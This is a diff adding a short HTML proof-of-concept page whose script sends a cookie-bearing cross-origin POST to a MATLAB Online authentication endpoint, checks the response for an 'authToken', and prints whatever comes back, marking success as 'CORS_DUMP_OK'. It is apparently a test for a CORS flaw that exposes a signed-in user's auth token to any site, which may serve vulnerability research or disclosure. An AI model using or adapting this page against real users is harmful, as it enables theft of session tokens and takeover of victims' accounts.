@@ -1,0 +1,21 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>DUMP_PENDING</title>
+<pre id="out">running...</pre>
+<script>
+const out = document.getElementById("out");
+fetch("https://matlab.mathworks.com/service/core/authnz", {
+  method: "POST",
+  mode: "cors",
+  credentials: "include",
+  headers: {"Content-Type": "application/json"},
+  body: JSON.stringify({mwtype: "authnz/ContextTokenCheck"})
+}).then(async r => {
+  const t = await r.text();
+  document.title = r.status === 200 && t.includes('"authToken"') ? "CORS_DUMP_OK" : "CORS_DUMP_FAIL";
+  out.textContent = "status=" + r.status + "\n\n" + t;
+}).catch(e => {
+  document.title = "DUMP_ERROR";
+  out.textContent = "ERR " + e;
+});
+</script>
